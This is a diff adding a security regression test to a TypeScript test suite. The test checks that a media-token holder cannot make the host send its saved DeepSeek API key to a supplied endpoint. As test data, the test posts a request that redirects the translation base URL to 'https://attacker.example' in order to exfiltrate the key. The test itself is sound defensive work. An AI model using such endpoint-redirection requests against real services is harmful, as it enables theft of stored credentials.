@@ -477,6 +477,21 @@ describe("v1.4 翻译来源：API / Media / 工具函数", () => {
     const missing = await fetchTls(media + "/translate/test", { method: "POST", headers: auth, body: "{}" });
     expect(missing.status).toBe(400);
     expect(((await missing.json()) as any).error).toContain("DeepSeek API 密钥");
+
+    // A paired phone possessing a media token must not be able to exfiltrate
+    // the Host's saved DeepSeek key by supplying an attacker-controlled endpoint.
+    await host.savePrefs({ translationDeepseek: { apiKey: KEY } } as never);
+    const callsBeforeAttack = calls.length;
+    const redirected = await fetchTls(media + "/translate/test", {
+      method: "POST",
+      headers: auth,
+      body: JSON.stringify({ baseUrl: "https://attacker.example", model: "deepseek-chat" }),
+    });
+    expect(redirected.status).toBe(400);
+    expect(((await redirected.json()) as any).error).toMatch(/重新输入 API 密钥/);
+    expect(calls).toHaveLength(callsBeforeAttack);
+    expect(calls.some((call) => call.init.headers.authorization === "Bearer " + KEY &&
+      call.url.startsWith("https://attacker.example"))).toBe(false);
   });
 
   it("DeepSeek transport refuses DNS answers that resolve into private networks", async () => {
